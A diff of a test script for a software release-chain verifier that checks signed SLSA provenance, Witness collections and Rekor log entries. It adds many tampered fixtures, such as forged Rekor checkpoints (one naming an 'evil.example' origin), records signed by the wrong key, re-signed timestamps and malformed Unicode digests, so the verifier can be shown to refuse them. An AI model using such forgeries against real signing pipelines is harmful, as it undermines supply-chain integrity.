@@ -1,7 +1,6 @@
 #!/usr/bin/env bash
-# proves: REQ-CHAIN-001-AC2, REQ-CHAIN-001-AC3, REQ-CHAIN-001-AC4, REQ-CHAIN-002-AC1, REQ-CHAIN-002-AC2, REQ-CHAIN-002-AC3, REQ-CHAIN-003-AC1, REQ-CHAIN-003-AC2, REQ-CHAIN-003-AC4, REQ-CHAIN-007-AC16
+# proves: REQ-CHAIN-001-AC2, REQ-CHAIN-001-AC3, REQ-CHAIN-001-AC4, REQ-CHAIN-002-AC1, REQ-CHAIN-002-AC2, REQ-CHAIN-002-AC3, REQ-CHAIN-003-AC1, REQ-CHAIN-003-AC2, REQ-CHAIN-007-AC16
 # proves: REQ-CHAIN-004-AC10 — a signed Build record is checked against the release key
-# proves: REQ-CHAIN-005-AC4 — apk-compare: the comparison job's result file is accepted only as a pass for Build's attested apk digests
 #
 # Tests for the plain verify script of the v0.3.0 release chain (rules 52, 53, 53b, 57 verify side, 58, 63,
 # 67). One KMS-backed release key
@@ -24,53 +23,66 @@
 # Real formats this models (Modelled on, read-only clones):
 #   Witness collection: predicateType https://witness.testifysec.com/attestation-collection/v0.1 inside a Statement
 #     _type https://in-toto.io/Statement/v0.1 (in-toto-witness docs/tutorials/artifact-policy.md:60-70). Statement v1 is accepted too.
-#   Signed policy (stage release): payloadType https://witness.testifysec.com/policy/v0.1, the payload is the policy JSON, not a Statement.
 #   SLSA provenance: https://slsa.dev/provenance/v1, Statement v1 (in-toto-attestation spec/predicates/provenance.md:3). Only v1 is allowed.
 #
 # THE CLI THIS TEST ASSUMES (the implementer matches it; anything else is a change to this header first):
-#   chain-verify.py policy make --template T.json (--tag vX.Y.Z | --ref REF) --out POLICY.json
-#       T.json {"repository":"owner/repo","stages":["build","sign","rebuild","check","release"]}. The key manifest in D (default: the template's
+#   chain-verify.py policy make --template T.json --tag vX.Y.Z [--ref REF] --out POLICY.json
+#       T.json {"repository":"owner/repo","stages":["build","sign","release"]}. The key manifest in D (default: the
+# template's
 #       directory) is checked FIRST, with the root key in D (see bin/chain-manifest-test.sh): `refused at manifest: ...` on any failure.
-#       POLICY.json {"tag","ref","repository","release_key":{"key_id","public_key"},"stages":[...]} and "dry_run": true for a branch ref.
-#       --tag T and --ref refs/tags/T make the same policy; T is taken as given (chain-verify.py holds no tag grammar, REQ-CHAIN-004-AC20); a branch ref refs/heads/<name> (the dry run's) makes a dry_run policy;
-#       a ref that is not refs/tags/<non-empty> or refs/heads/<non-empty> (refs/tags/, refs/pull/N/merge) and the snapshot version v0.0.0 exit 1 ("tag" / "snapshot").
+#       POLICY.json {"tag","ref","repository","release_key":{"key_id","public_key"},"stages":[...]}; a policy is never a
+# dry run.
+#       --tag T alone makes the ref refs/tags/T; T is taken as given (chain-verify.py holds no tag grammar,
+# REQ-CHAIN-004-AC20).
+#       --tag T with --ref REF names the ref the run is on: REF must be exactly refs/tags/T (a pushed tag) or
+# refs/heads/main (the
+#       hotfix start, a dispatch on main); any other REF, and --ref alone, exit 1 `refused at policy: ...`; the snapshot
+# version v0.0.0 too.
 #   chain-verify.py verify --policy POLICY.json --stage NAME --record REC.json
 #       Checks, any failure exit 1 with the cause on stderr as `refused at <stage>: <reason>`: the envelope (one signature, no certificate
 #       field, canonical base64, strict JSON, UTF-8 only: "envelope"), the signature by the policy's release key ("signature"; a record signed
 #       by another key, by the building job's throwaway key, or unsigned all end here), the record type bound to the stage ("predicate":
-#       Witness collection only for build/rebuild/check/release (release: the collections release-verify and release-publish, the Witness move of ruling Q-e), SLSA provenance v1 only for sign, the Witness policy payloadType for release too),
+#       Witness collection only for build/release (build: the collections apk, build and scanners; release:
+# release-verify and release-publish),
+#       SLSA provenance v1 only for sign, the Witness policy payloadType for release too),
 #       for provenance the ref inside it (buildDefinition.externalParameters.ref) equal to the policy's ref ("ref"), and no token in a
-#       Witness collection's environment. Provenance whose predicate says dryRun true is refused under a non-dry policy ("dry"). Dry-run
-#       policies are accepted for stage sign only.
+#       Witness collection's environment. The stages are build, sign and release: there is no rebuild or check stage.
 #   chain-verify.py stage-start --stage NAME --previous PREV --record REC.json --digests D.json --policy POLICY.json
-#       STAGE PAIRS (rule 58): rebuild<-build, check<-build, sign<-build, release<-{build, sign, rebuild, check}; any other pair is refused
+#       STAGE PAIRS: sign<-build, release<-{build, sign}; any other pair (rebuild and check are no stages) is refused
 #       ("stage"). Runs the SAME verification as verify for stage PREV, then compares digests exactly: for a SLSA provenance record the
 #       subjects equal D.json's entries; for a Witness collection the product subject file:digests.json has sha256 == the sha256 of D.json's
 #       bytes (equal, not subset or superset); exit 1 with PREV and the cause in the message.
 #   chain-verify.py sign --check --aws AWS --digests D.json --build-record REC.json (--template T.json | --policy POLICY.json)
 #                   --out DIR
-#       exactly ONE of --template (the committed template; the per-tag policy is made here from GITHUB_REF, which must be refs/tags/vX.Y.Z[-rcN]
-#       on a push, or a branch on workflow_dispatch = a dry run) and --policy (a finished policy). Build's record is verified as stage build
+#       exactly ONE of --template (the committed template; the per-tag policy is made here from the environment: a
+# pushed tag
+#       (GITHUB_REF=refs/tags/vX.Y.Z, GITHUB_EVENT_NAME=push, RELEASE_TAG=vX.Y.Z the same tag) or a dispatch on main
+#       (GITHUB_REF=refs/heads/main, GITHUB_EVENT_NAME=workflow_dispatch, RELEASE_TAG=vX.Y.Z); any other combination is
+# refused) and
+#       --policy (a finished policy). The commit the provenance names is RELEASE_COMMIT (40 lowercase hex), not
+# GITHUB_SHA.
+#       Build's record is verified as stage build
 #       FIRST, D.json must be the file its product subject attests by sha256 ("digest") and must pass the format check ("format"); only then
 #       it writes the unsigned in-toto Statement v1 (SLSA provenance v1) to a temp file and runs EXACTLY
 #       the DSSE kind of kms-sign (KA-2, nothing is signed by cosign): ONE `aws kms sign --key-id alias/fosterstack-release-signing --message-type DIGEST --signing-algorithm RSASSA_PKCS1_V1_5_SHA_256` over the
 #       sha256 of the PAE of the statement bytes, then ONE dsse 0.0.1 entry POSTed to the Rekor v1 the signing config <template dir>/cosign-signing-config.json names (no certificate authority, sign-in service or
 #       timestamp authority; the key is named by its alias, never by an ARN, a token or a file), then writes DIR/provenance.bundle.json and DIR/provenance.json (the bundle's DSSE envelope) and checks it
 #       with `verify` under the same policy before it prints ok; any refusal removes DIR. A bundle that carries a certificate is refused.
+#   chain-verify.py bind-check --policy POLICY.json --record REC.json --file F --product check-results/NAME
+#       the scanners record is a record of stage build; its digests.json material is not read.
 #   --rekor-entries ENTRIES.json (verify, stage-start) names the Rekor entries file of a provenance or a release
 #   policy. No subcommand takes a
-#   trust root or a clock. check-build-record, bind-items, bind-check, check-list, sign-records, rc-proof,
-#   apk-compare, actions, record-env
-#   and hostile-* are tested below.
+#   trust root or a clock. check-build-record, bind-items, bind-check, sign-records,
+#   actions and record-env
+#   are tested below. check-list, apk-compare and rc-proof are gone.
 
 set -euo pipefail
 # the runner's own GITHUB_REF / GITHUB_EVENT_NAME (refs/pull/N/merge, pull_request ...) must never leak into a case: every case that
 # needs them sets both itself
-unset GITHUB_REF GITHUB_EVENT_NAME GITHUB_WORKFLOW_REF
+unset GITHUB_REF GITHUB_EVENT_NAME GITHUB_WORKFLOW_REF RELEASE_TAG RELEASE_COMMIT
 root=$(cd "$(dirname "$0")/.." && pwd)
 cv="$root/bin/chain-verify.py"
 work=$(mktemp -d); trap 'rm -rf "$work" 2> /dev/null || sudo -n rm -rf "$work"' EXIT
-FXDIR="$work/fx"; mkdir -p "$FXDIR"   # fixture strings that name a download tool are written here by quoted here-documents (pin-age proves them as text)
 pass=0 failn=0
 ok()   { pass=$((pass + 1)); echo "ok   $1"; }
 bad()  { failn=$((failn + 1)); echo "FAIL $1"; }
@@ -134,7 +146,8 @@ def b64(b): return base64.b64encode(b).decode()
 def gitoid(data, algo): return hashlib.new(algo, b"blob %d\0" % len(data) + data).hexdigest()
 def pae(t, b): return b"DSSEv1 %d %s %d %s" % (len(t.encode()), t.encode(), len(b), b)
 REPO = "fosterstack/cache"
-T, T2, TRC, DRYREF = "refs/tags/v0.3.0", "refs/tags/v0.3.1", "refs/tags/v0.3.0-rc1", "refs/heads/hostile-proof/x"
+T, T2, TRC = "refs/tags/v0.3.0", "refs/tags/v0.3.1", "refs/tags/v0.3.0-rc1"
+MAINREF, BRANCHREF = "refs/heads/main", "refs/heads/hostile-proof/x"
 STMT = {"v0.1": "https://in-toto.io/Statement/v0.1", "v1": "https://in-toto.io/Statement/v1"}
 DSSE = "application/vnd.in-toto+json"
 PROV_URI = "https://slsa.dev/provenance/v1"
@@ -173,7 +186,7 @@ def add_proof(e, sign, log_der, pos=2, n=5):
                            "checkpoint": {"envelope": note + "\n\u2014 rekor.sigstore.dev " + base64.b64encode(sg).decode() + "\n"}}
     return e
 
-def rekor_entry(payload, sig, keyname="rel", index="7", body_mut=None, cb_mut=None):
+def rekor_entry(payload, sig, keyname="rel", index="7", body_mut=None, cb_mut=None, itime="1761800000", pos=2, n=5):
     """A Rekor v1 dsse entry for this payload and signature, whose verifier is the public key of `keyname`, signed by this run's Rekor key."""
     body = {"apiVersion": "0.0.1", "kind": "dsse", "spec": {"envelopeHash": {"algorithm": "sha256", "value": "0" * 64},
             "payloadHash": {"algorithm": "sha256", "value": hashlib.sha256(payload).hexdigest()},
@@ -182,12 +195,14 @@ def rekor_entry(payload, sig, keyname="rel", index="7", body_mut=None, cb_mut=No
     cb = b64(json.dumps(body, sort_keys=True, separators=(",", ":")).encode())
     if cb_mut: cb = cb_mut(cb)
     log_id = der_sha_early("rekor")
-    canon = json.dumps({"body": cb, "integratedTime": 1761800000, "logID": log_id, "logIndex": int(index)}, sort_keys=True, separators=(",", ":")).encode()
+    canon = json.dumps({"body": cb, "integratedTime": int(itime), "logID": log_id, "logIndex": int(index)},
+                       sort_keys=True, separators=(",", ":")).encode()
     set_sig = sh("openssl", "dgst", "-sha256", "-sign", p("rekor.key"), p("rekor.set.in")) if open(p("rekor.set.in"), "wb").write(canon) else b""
-    e = {"logIndex": index, "integratedTime": "1761800000", "logId": {"keyId": b64(bytes.fromhex(log_id))}, "kindVersion": {"kind": "dsse", "version": "0.0.1"},
+    e = {"logIndex": index, "integratedTime": itime, "logId": {"keyId": b64(bytes.fromhex(log_id))},
+            "kindVersion": {"kind": "dsse", "version": "0.0.1"},
             "canonicalizedBody": cb, "inclusionPromise": {"signedEntryTimestamp": b64(set_sig)}}
     def _sg(note): open(p("rekor.note.in"), "wb").write(note); return sh("openssl", "dgst", "-sha256", "-sign", p("rekor.key"), p("rekor.note.in"))
-    return add_proof(e, _sg, sh("openssl", "pkey", "-pubin", "-in", p("rekor.pub"), "-outform", "DER"))
+    return add_proof(e, _sg, sh("openssl", "pkey", "-pubin", "-in", p("rekor.pub"), "-outform", "DER"), pos, n)
 genkey("throwaway", "-algorithm", "ED25519")                           # the building job's own key (Witness 0.12.0 with a file key): its records are refused
 def der_sha(name): return hashlib.sha256(sh("openssl", "pkey", "-pubin", "-in", p(name + ".pub"), "-outform", "DER")).hexdigest()
 def sign_file(key, path):
@@ -202,7 +217,7 @@ os.makedirs(p("keys-otherroot"), exist_ok=True)
 for _f in ("release-key-root.pub", "release-key-manifest.json"): shutil.copy(p(_f), p("keys-otherroot/" + _f))
 open(p("keys-otherroot/release-key-manifest.sig"), "w").write(b64(sign_file("otherroot", p("release-key-manifest.json"))) + "\n")
 KEYID = "awskms:///alias/fosterstack-release-signing"      # what Witness 0.12.0 writes as the keyid of a KMS signature (go-witness signer/kms/aws/signer.go)
-STAGE_LIST = ["build", "sign", "rebuild", "check", "release"]
+STAGE_LIST = ["build", "sign", "release"]        # the release policy has no rebuild and no check stage
 json.dump({"repository": REPO, "stages": STAGE_LIST}, open(p("template.json"), "w"))
 def full_dir(d):      # an alternate key directory is a whole policy directory: the template and the pins sit beside the manifest
     os.makedirs(p(d), exist_ok=True)
@@ -252,7 +267,6 @@ def record(name, ptype, subjects, key="rel", signed=True, stmt="v1", dsse=DSSE, 
                     "material": [wrong, nm(P + "material/v0.1/file:digests.json"), subj[1]],
                     # the right file name but its digest set has only a gitoid, no sha256 key
                     "gitoidonly": [dict(subj[0], digest={k: v for k, v in subj[0]["digest"].items() if k != "sha256"}), subj[1]]}[coll_variant]
-        # the environment attestor records GITHUB_REF (witnessed-local.sh runs it); the verifier binds the collection to the policy's ref by it
         env_att = coll_env if coll_env is not None else [{"os": "linux", "variables": {"GITHUB_REF": coll_ref or ref}}]
         if not coll_variant:
             idata = open(p("items.json"), "rb").read()
@@ -310,7 +324,9 @@ FMT = {"foobar": {"foo": "bar"}, "sha512": dict(D, apk="sha512:" + "c" * 128), "
        # Python's ^[a-z0-9-]+$ accepts a trailing newline, \d and \w accept Arabic-Indic digits and accented letters
        "newlinename": {"image-production\n": D["image-production"], "image-fips": D["image-fips"], "apk": D["apk"]},
        "unicodename": {"imag\u00e9-production": D["image-production"], "image-fips": D["image-fips"], "apk": D["apk"]},
-       "unicodehex": dict(D, apk="sha256:" + "\u0663" * 64), "fullwidthhex": dict(D, apk="sha256:" + "\uff41" * 64)}
+       "unicodehex": dict(D, apk="sha256:" + "\u0663" * 64), "fullwidthhex": dict(D, apk="sha256:" + "\uff41" * 64),
+       "nopfx": dict(D, apk="c" * 64), "nohex": dict(D, apk="sha256:"), "upperpfx": dict(D, apk="SHA256:" + "c" * 64),
+       "sha1pfx": dict(D, apk="sha1:" + "c" * 64)}
 for k, v in FMT.items(): dj("digests-%s.json" % k, v)
 open(p("digests-dupkey.json"), "w").write('{"image-production":"sha256:%s","image-fips":"sha256:%s","apk":"sha256:%s","apk":"sha256:%s"}' % ("a" * 64, "b" * 64, "d" * 64, "c" * 64))
 open(p("digests-notobject.json"), "w").write('["sha256:%s"]' % ("a" * 64))
@@ -359,6 +375,27 @@ RK_ENTRY = {   # name: (what is wrong, builder)
     "itnum": ("an integrated time spelled as a number", _mut(_edit(["integratedTime"], 1761800000))), "itfloat": ("an integrated time spelled as a float", _mut(_edit(["integratedTime"], 1761800000.0))),
     "itplus": ("an integrated time spelled with a plus", _mut(_edit(["integratedTime"], "+1761800000"))), "itzero": ("an integrated time with a leading zero", _mut(_edit(["integratedTime"], "01761800000"))),
 }
+CD_FIELDS = {"idx": (["logIndex"], "7"), "it": (["integratedTime"], "1761800000"),
+             "pidx": (["inclusionProof", "logIndex"], "2"), "psize": (["inclusionProof", "treeSize"], "5")}
+CD_SPELL = {"lead0": lambda v: "0" + v, "plus": lambda v: "+" + v, "space": lambda v: " " + v,
+            "dot": lambda v: v + ".0", "empty": lambda v: "", "uni": lambda v: "".join(chr(0x660 + int(c)) for c in v)}
+def _cd(field, kind):
+    path, real = CD_FIELDS[field]
+    spelled = CD_SPELL[kind](real)
+    def go(payload, sig):
+        if field in ("idx", "it") and kind not in ("dot", "empty"):
+            return rekor_entry(payload, sig, **{"index" if field == "idx" else "itime": spelled})
+        e = rekor_entry(payload, sig); _edit(path, spelled)(e); return e
+    return go
+for _f in CD_FIELDS:
+    for _k in CD_SPELL:
+        RK_ENTRY["cd_%s_%s" % (_f, _k)] = ("%s spelled %r" % (_f, _k), _cd(_f, _k))
+RK_ENTRY["cd_ok_a"] = ("zeros: logIndex 0, integratedTime 0, proof leaf 0 of 1",
+                       lambda pl, sg: rekor_entry(pl, sg, index="0", itime="0", pos=0, n=1))
+RK_ENTRY["cd_ok_b"] = ("sevens: integratedTime 7, proof leaf 6 of 7",
+                       lambda pl, sg: rekor_entry(pl, sg, index="7", itime="7", pos=6, n=7))
+RK_ENTRY["cd_ok_c"] = ("multi-digit: logIndex 100, integratedTime 1000, proof leaf 3 of 10",
+                       lambda pl, sg: rekor_entry(pl, sg, index="100", itime="1000", pos=3, n=10))
 RK_FILE = {    # the entries file itself
     "utf16": ("an entries file in UTF-16", lambda pl, sg: json.dumps({"entries": [rekor_entry(pl, sg)]}).encode("utf-16")),
     "nan": ("an entries file holding NaN", lambda pl, sg: json.dumps({"entries": [rekor_entry(pl, sg)], "x": 0}).replace('"x": 0', '"x": NaN').encode()),
@@ -371,13 +408,64 @@ RK_FILE = {    # the entries file itself
     "none": ("no entries file at all", lambda pl, sg: None),
 }
 for _n, (_, _f) in list(RK_ENTRY.items()) + list(RK_FILE.items()): _rv(_n, _f)
+RDER = sh("openssl", "pkey", "-pubin", "-in", p("rekor.pub"), "-outform", "DER")
+PEMR = open(p("rel.pub")).read()
+RELDER64 = b64(sh("openssl", "pkey", "-pubin", "-in", p("rel.pub"), "-outform", "DER"))
+def _resign_set(e, key="rekor"):
+    lid = base64.b64decode(e["logId"]["keyId"]).hex()
+    canon = json.dumps({"body": e["canonicalizedBody"], "integratedTime": int(e["integratedTime"]), "logID": lid,
+                        "logIndex": int(e["logIndex"])}, sort_keys=True, separators=(",", ":")).encode()
+    open(p("h2.set.in"), "wb").write(canon)
+    sig = sh("openssl", "dgst", "-sha256", "-sign", p(key + ".key"), p("h2.set.in"))
+    e["inclusionPromise"]["signedEntryTimestamp"] = b64(sig)
+def _cp(edit, key="rekor", signed=True):     # the note edited and signed again by `key`, under the Rekor key's hint
+    def f(e):
+        note = edit(e["inclusionProof"]["checkpoint"]["envelope"].split("\n\n")[0] + "\n")
+        open(p("h2.note.in"), "wb").write(note.encode())
+        sg = sh("openssl", "dgst", "-sha256", "-sign", p(key + ".key"), p("h2.note.in"))
+        line = "\n\u2014 rekor.sigstore.dev " + b64(hashlib.sha256(RDER).digest()[:4] + sg) + "\n"
+        e["inclusionProof"]["checkpoint"]["envelope"] = note + (line if signed else "\n")
+    return f
+def _bm(f): return lambda pl, sg: rekor_entry(pl, sg, body_mut=f)
+def _ver(v): return _bm(lambda b: b["spec"]["signatures"][0].update(verifier=b64(v.encode())))
+def _sig0(b): return b["spec"]["signatures"][0]
+def _other_log(e): e["logId"]["keyId"] = b64(bytes.fromhex(der_sha_early("otherroot"))); _resign_set(e)
+def _bad_path(e): e["inclusionProof"]["hashes"][0] = b64(b"\x00" * 32)
+def _del_root(e): del e["inclusionProof"]["rootHash"]
+def _set_other(e): _resign_set(e, "other")
+def _two(*es): return lambda pl, sg: json.dumps({"entries": [x(pl, sg) for x in es]}).encode()
+def _good(pl, sg): return rekor_entry(pl, sg)
+def _bad_sig(pl, sg): return rekor_entry(pl, b"another signature")
+def _bad_key(pl, sg): return rekor_entry(pl, sg, "other")
+_w32 = "\n".join(RELDER64[i:i + 32] for i in range(0, len(RELDER64), 32))
+WRAP32 = "-----BEGIN PUBLIC KEY-----\n" + _w32 + "\n-----END PUBLIC KEY-----\n"
+RK_H2 = {
+    "sigs_two": _bm(lambda b: b["spec"].update(signatures=b["spec"]["signatures"] * 2)),
+    "sigs_zero": _bm(lambda b: b["spec"].update(signatures=[])),
+    "sigs_nokey": _bm(lambda b: b["spec"].pop("signatures")),
+    "ver_absent": _bm(lambda b: _sig0(b).pop("verifier")), "ver_notkey": _ver("not a key"),
+    "ver_b64bad": _bm(lambda b: _sig0(b).update(verifier="!!!")), "ver_two": _ver(PEMR + PEMR),
+    "ver_lead_nl": _ver("\n" + PEMR), "ver_trail_nl": _ver(PEMR + "\n"), "ver_lead_sp": _ver("  " + PEMR),
+    "ver_nonl": _ver(PEMR.rstrip("\n")), "ver_crlf": _ver(PEMR.replace("\n", "\r\n")),
+    "ver_text_before": _ver("note\n" + PEMR), "ver_text_after": _ver(PEMR + "note\n"), "ver_wrap32": _ver(WRAP32),
+    "apiver": _bm(lambda b: b.update(apiVersion="0.0.2")), "kv_ver": _mut(_edit(["kindVersion", "version"], "0.0.2")),
+    "paysha_alg": _bm(lambda b: b["spec"]["payloadHash"].update(algorithm="sha512")),
+    "logid_other": _mut(_other_log), "set_otherkey": _mut(_set_other), "path_bad": _mut(_bad_path),
+    "proof_noroot": _mut(_del_root),
+    "cp_root": _mut(_cp(lambda n: n.replace(n.split("\n")[2], b64(b"\x02" * 32)))),
+    "cp_origin": _mut(_cp(lambda n: n.replace("rekor.sigstore.dev - ", "evil.example - "))),
+    "cp_size": _mut(_cp(lambda n: n.replace("\n5\n", "\n6\n", 1))),
+    "cp_otherkey": _mut(_cp(lambda n: n, key="other")), "cp_nosig": _mut(_cp(lambda n: n, signed=False)),
+    "two_badgood": _two(_bad_sig, _good), "two_goodbad": _two(_good, _bad_sig),
+    "two_badbad": _two(_bad_sig, _bad_key), "two_badbad2": _two(_bad_key, _bad_sig),
+}
+for _n, _f in RK_H2.items(): _rv("h2_" + _n, _f)
 add("sign_prov_v0.2", "https://slsa.dev/provenance/v0.2", D)
-for s in ("build", "rebuild", "check", "release"): add(s + "_as_sign", PROV, D)
+for s in ("build", "release"): add(s + "_as_sign", PROV, D)
 add("sign_rc", PROV, D, ref=TRC)
 add("sign_othertag", PROV, D, ref=T2)
 add("sign_branch", PROV, D, ref="refs/heads/main")
-add("sign_br", PROV, D, ref=DRYREF, predicate={"dryRun": True})            # what a dry run's Sign writes (ref = the branch, dryRun true)
-add("sign_flag_tag", PROV, D, predicate={"dryRun": True})                # dryRun true even though the ref IS the tag: Release must still refuse
+add("sign_br", PROV, D, ref=MAINREF)            # what a dispatch on main writes (the hotfix start): the ref is main
 # branches NAMED like the tag: a "last path segment" ref comparison accepts these
 add("sign_brtag", PROV, D, ref="refs/heads/v0.3.0")
 _cfg = slsa_ok(T)       # Q2b: the run's ref is the tag, the calling workflow's ref is the branch named like the tag
@@ -426,8 +514,9 @@ add("build_badsubj", COLL, None, stmt="v0.1", payload=json.dumps({"_type": STMT[
 add("build_coll_v1", COLL, None, stmt="v1", coll_file="digests.json")
 add("build_coll_plus", COLL, None, stmt="v0.1", coll_file="digests-extra.json")
 for v in ("wrongname", "dup", "dup2", "bak", "xname", "evilhost", "material", "gitoidonly"): add("build_coll_" + v, COLL, None, stmt="v0.1", coll_file="digests.json", coll_variant=v)
-add("build_coll_dry", COLL, None, stmt="v0.1", coll_file="digests.json", coll_ref=DRYREF)           # a dry run's Build ran on the branch
-add("build_coll_badval_dry", COLL, None, stmt="v0.1", coll_file="digests-badval.json", coll_ref=DRYREF)
+# a dispatch on main (the hotfix start), and a build on another branch
+add("build_coll_main", COLL, None, stmt="v0.1", coll_file="digests.json", coll_ref=MAINREF)
+add("build_coll_branch", COLL, None, stmt="v0.1", coll_file="digests.json", coll_ref=BRANCHREF)
 add("build_coll_swapped", COLL, None, stmt="v0.1", coll_file="digests-swapped.json")
 # tag binding (the environment attestor's GITHUB_REF is compared with the policy's ref): rc tag, other tag, branch, no variable, no attestor, two attestors
 add("build_coll_rcref", COLL, None, stmt="v0.1", coll_file="digests.json", coll_ref=TRC)
@@ -678,7 +767,21 @@ SUBJ_BAD = {"absent": None, "null": "NULL", "num": 17, "dict": {}, "strlist": ["
             "digestnull": [dict(_G, digest={"sha256": None})], "short": [dict(_G, digest={"sha256": "a" * 63})], "long": [dict(_G, digest={"sha256": "a" * 65})],
             "upper": [dict(_G, digest={"sha256": "A" * 64})], "nothex": [dict(_G, digest={"sha256": "g" * 64})], "sha1len": [dict(_G, digest={"sha1": "a" * 64})],
             "sha512len": [dict(_G, digest={"sha512": "a" * 64})], "algupper": [dict(_G, digest={"SHA256": "a" * 64})], "algempty": [dict(_G, digest={"": "a" * 64})],
-            "second": [_G, {"name": "x"}]}
+            "second": [_G, {"name": "x"}],
+            "sha1short": [dict(_G, digest={"sha1": "a" * 39})], "sha1long": [dict(_G, digest={"sha1": "a" * 41})],
+            "sha1upper": [dict(_G, digest={"sha1": "A" * 40})], "sha384short": [dict(_G, digest={"sha384": "a" * 95})],
+            "sha384long": [dict(_G, digest={"sha384": "a" * 97})],
+            "sha384upper": [dict(_G, digest={"sha384": "A" * 96})],
+            "sha384nothex": [dict(_G, digest={"sha384": "g" * 96})],
+            "sha512short": [dict(_G, digest={"sha512": "a" * 127})],
+            "sha512long": [dict(_G, digest={"sha512": "a" * 129})],
+            "sha512upper": [dict(_G, digest={"sha512": "A" * 128})],
+            "sha1uni": [dict(_G, digest={"sha1": "\u0663" * 40})],
+            "sha256uni": [dict(_G, digest={"sha256": "\u0663" * 64})],
+            "sha384uni": [dict(_G, digest={"sha384": "\u0663" * 96})],
+            "sha512uni": [dict(_G, digest={"sha512": "\u0663" * 128})],
+            "sha256wide": [dict(_G, digest={"sha256": "\uff41" * 64})],
+            "sha256nl": [dict(_G, digest={"sha256": "a" * 64 + "\n"})]}
 def _subj_payload(pt, subj, st="v1", pred=None):
     o = {"_type": STMT[st], "predicateType": pt, "predicate": pred if pred is not None else prov_predicate(pt, None)}
     if subj is not None: o["subject"] = None if subj == "NULL" else subj
@@ -686,7 +789,9 @@ def _subj_payload(pt, subj, st="v1", pred=None):
 for _k, _v in SUBJ_BAD.items():
     add("sign_subj_" + _k, PROV, None, payload=_subj_payload(PROV, _v))
     add("build_subj_" + _k, COLL, None, stmt="v0.1", payload=_subj_payload(COLL, _v, "v0.1", {"name": "build", "attestations": ENVATT}))
-add("sign_subj_ok", PROV, None, payload=_subj_payload(PROV, [_G, {"name": "b", "digest": {"sha512": "b" * 128, "sha1": "c" * 40}}]))
+add("sign_subj_ok", PROV, None, payload=_subj_payload(PROV, [
+    _G, {"name": "b", "digest": {"sha512": "b" * 128, "sha1": "c" * 40}},
+    {"name": "c", "digest": {"sha384": "d" * 96, "sha256": "0123456789abcdef" * 4}}]))
 add("build_subj_ok", COLL, None, stmt="v0.1", payload=_subj_payload(COLL, [{"name": "f", "digest": {"sha256": "a" * 64, "gitoid:sha1": "gitoid:blob:sha1:" + "b" * 40}}], "v0.1", {"name": "build", "attestations": ENVATT}))
 add("sign_type_v02", PROV, None, payload=json.dumps({"_type": "https://in-toto.io/Statement/v0.2", "predicateType": PROV, "predicate": SLSA_OK, "subject": [_G]}).encode())
 add("sign_ptype_num", PROV, None, payload=json.dumps({"_type": STMT["v1"], "predicateType": 5, "predicate": SLSA_OK, "subject": [_G]}).encode())
@@ -727,7 +832,7 @@ for _nm, _ed in (("ptype_num", lambda r: r.__setitem__("payloadType", 5)), ("pty
     mutate_field("sign_prov", "env_" + _nm, _ed)
     mutate_field("sign_prov", "env_" + _nm, _ed)
 # ---- PR 4 (advisor 0386, read-back verifier-bindings): bind-items and check-list ----
-# items.json is a PRODUCT of Build's record next to digests.json; the six Check records (scanners, acceptance, runtime of each of the two runners) are Witness collections
+# items.json is a PRODUCT of Build's record next to digests.json; the one Check record (scanners, of the one runner ubuntu-24.04: REQ-REL-017-AC12) is a Witness collection
 # named for their step, signed by release.yml (its sign jobs) at the tag, whose MATERIAL file:witness-build/digests.json carries the sha256 of Build's digest list.
 MAT = "https://witness.dev/attestations/material/v0.1/file:"
 PRD = "https://witness.dev/attestations/product/v0.1/file:"
@@ -749,6 +854,10 @@ for _sb in ("modules-sbom-fips", "modules-sbom-standard", "sbom-fips", "sbom-pro
     add("si_no_" + _sb, COLL, None, stmt="v0.1", payload=_coll("build", _prods("items-no-%s.json" % _sb)))
 dj("items-badsbom.json", dict(ITEMS, **{"sbom-fips": "sha256:" + "G" * 64}))
 add("si_bad", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items-badsbom.json")))
+for _k, _v in {"63": "sha256:" + "4" * 63, "65": "sha256:" + "4" * 65, "upper": "sha256:" + "A" * 64, "nopfx": "4" * 64,
+               "uni": "sha256:" + "\u0663" * 64, "nl": "sha256:" + "4" * 64 + "\n"}.items():
+    dj("items-bad-%s.json" % _k, dict(ITEMS, **{"sbom-fips": _v}))
+    add("si_bad_" + _k, COLL, None, stmt="v0.1", payload=_coll("build", _prods("items-bad-%s.json" % _k)))
 dj("items-dupkey.json", {})
 open(p("items-dupkey.json"), "w").write(json.dumps(ITEMS)[:-1] + ', "sbom-fips": "sha256:' + "4" * 64 + '"}')
 add("si_dup", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items-dupkey.json")))
@@ -758,17 +867,19 @@ add("bi_dup", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json
 add("bi_material", COLL, None, stmt="v0.1", payload=_coll("build", [_prods("items.json")[0], {"name": MAT + "items.json", "digest": {"sha256": _fsha("items.json")}}]))
 add("bi_otherkey", COLL, None, stmt="v0.1", key="other", payload=_coll("build", _prods("items.json")))
 add("bi_unsigned", COLL, None, stmt="v0.1", payload=_coll("build", _prods("items.json")), signed=False)
-CK_RUNNERS = ("ubuntu-24.04", "ubuntu-24.04-arm")
-CK_STEPS = ("scanners", "acceptance", "runtime")
+CK_RUNNERS = ("ubuntu-24.04",)        # REQ-REL-017-AC12: the release's Check is one runner (amd64) ...
+CK_STEPS = ("scanners",)              # ... and one record
+OLD_RUNNERS = ("ubuntu-24.04", "ubuntu-24.04-arm")      # records of the second chip and of the steps the release no longer runs are still BUILT here, to be refused
+OLD_STEPS = ("scanners", "acceptance", "runtime")
 def _chk(name, step, key="rel", digests="digests.json", signed=True, subj=None, ref=T, runner="", mats=None):
     # a runner's product differs from the other runner's (two records of different bytes: a record repeated for the other runner is a duplicate)
     add(name, COLL, None, stmt="v0.1", signed=signed, key=key,
         payload=_coll(step, subj if subj is not None else [{"name": PRD + "check-results/%s.json" % step, "digest": {"sha256": hashlib.sha256((runner + step).encode()).hexdigest()}}], ref,
                       [_mbody(digests)] if mats is None else mats))
-for _r in CK_RUNNERS:
-    for _sn in CK_STEPS: _chk("c_%s_%s" % (_r, _sn), _sn, runner=_r)
-for _r in CK_RUNNERS:
-    for _sn in CK_STEPS: _chk("co_%s_%s" % (_r, _sn), _sn, digests="digests-other.json", runner=_r)      # all six agree with each other, not with Build's list
+for _r in OLD_RUNNERS:
+    for _sn in OLD_STEPS: _chk("c_%s_%s" % (_r, _sn), _sn, runner=_r)
+for _r in OLD_RUNNERS:
